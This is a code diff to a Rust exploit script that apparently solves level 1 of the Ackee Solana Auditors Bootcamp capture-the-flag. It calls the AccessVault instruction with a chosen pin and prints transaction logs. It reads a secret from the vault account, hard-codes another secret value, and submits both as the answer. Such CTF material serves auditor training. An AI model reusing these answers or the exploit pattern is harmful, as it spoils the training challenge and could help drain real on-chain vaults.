@@ -11,12 +11,14 @@
 //! that is the offender identity here — and the vault PDA derivation.
 //!
 //! Level directory (IDL, tests, HINTS/ — progressive spoilers):
-//! https://github.com/Ackee-Blockchain/Solana-Auditors-Bootcamp/tree/bc0d25cce79b482599a2dde37c3fb112e17e9d0d/Capture-the-Flag/level-1
+//! https://github.com/Ackee-Blockchain/Solana-Auditors-Bootcamp/tree/bc0d25c/Capture-the-Flag/level-1
+
+use ctf::solana::ackee::level_1::*;
 
 use anchor_client::{
     Client, Cluster, anchor_lang::solana_program::system_program,
 };
-use ctf::solana::ackee::level_1::*;
+use solana_transaction_status_client_types::UiTransactionEncoding;
 
 pub struct Exploit;
 
@@ -33,18 +35,43 @@ pub async fn attack(
     // Level 1's types (instruction args, account structs) are re-exported
     // from this level module via the CPI crate.
     let client = Client::new(Cluster::Localnet, offender.keypair.clone());
+    println!("Target program ID: {}", target.program_id);
     let program = client.program(target.program_id)?;
 
-    program
+    let rpc = offender.rpc_client();
+
+    let sig = program
         .request()
         .accounts(accounts::AccessVault {
             system_program: system_program::ID,
             explorer: offender.pubkey(),
             ancient_vault,
         })
-        .args(instruction::AccessVault { _pin: 0 })
+        .args(instruction::AccessVault { _pin: 0x8 })
         .send()
         .await?;
+
+    let tx = rpc.get_transaction(&sig, UiTransactionEncoding::Base64).await?;
+    let logs = tx
+        .transaction
+        .meta
+        .and_then(|meta| meta.log_messages.map_or_else(|| None, Some));
+
+    for line in logs.unwrap_or_default() {
+        println!("{line}");
+    }
+
+    let account: state::AncientVault =
+        program.account(target.vault_pda()).await?;
+    println!("secret2: {}", account.secret2);
+
+    let secret1 =
+        "f12204deadbe4fb5bbf232ddaed88052d91739ef21245437dc41de016e06c7f5";
+
+    // let secret2 =
+    //     "81e538870547130f1418f79a6a8bd378e1e21c5ad6d5e27ef6e6c478fac44714";
+
+    submit_answer!([secret1, &account.secret2])?;
 
     Ok(())
 }
